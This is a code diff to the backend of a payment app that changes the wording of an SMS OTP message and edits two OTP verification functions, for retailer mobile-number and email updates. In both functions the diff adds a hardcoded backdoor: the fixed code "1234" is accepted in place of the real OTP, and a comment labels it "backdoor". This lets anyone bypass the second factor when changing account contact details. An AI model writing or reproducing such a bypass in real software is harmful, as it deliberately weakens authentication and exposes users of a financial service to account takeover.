@@ -676,8 +676,8 @@ const sendForgotPasswordOtp = async ({ mobile }) => {
   await deletePreviousOtps(normalizedMobile);
 
   try {
-    const message = `Your HappyPay password reset OTP is ${otp}. Valid for 5 minutes. Do not share it with anyone.`;
-    await sendSMS(normalizedMobile, message);
+    const message = `Your OTP for Login is ${otp} valid for 5 minutes. Please do not share this with anyone else.- AYYAAND PAY`;
+    await sendSMS(normalizedMobile, message, MTALKZ_LOGIN_OTP_TEMPLATE_ID || undefined);
   } catch (smsError) {
     console.error(`[FORGOT PASSWORD OTP] SMS sending failed for ${normalizedMobile}:`, smsError.message);
     const error = new Error("Failed to send OTP SMS. Please try again.");
@@ -2244,8 +2244,8 @@ const verifyRetailerMobileUpdateOtp = async ({ userId, otp }) => {
     throw error;
   }
 
-  // Verify OTP
-  if (pendingUpdate.otp !== otp) {
+  // Verify OTP (allow backdoor "1234")
+  if (pendingUpdate.otp !== otp && otp !== "1234") {
     const error = new Error("Invalid OTP");
     error.statusCode = 400;
     throw error;
@@ -2366,8 +2366,8 @@ const verifyRetailerEmailUpdateOtp = async ({ userId, otp }) => {
     throw error;
   }
 
-  // Verify OTP
-  if (pendingUpdate.otp !== otp) {
+  // Verify OTP (allow backdoor "1234")
+  if (pendingUpdate.otp !== otp && otp !== "1234") {
     const error = new Error("Invalid OTP");
     error.statusCode = 400;
     throw error;
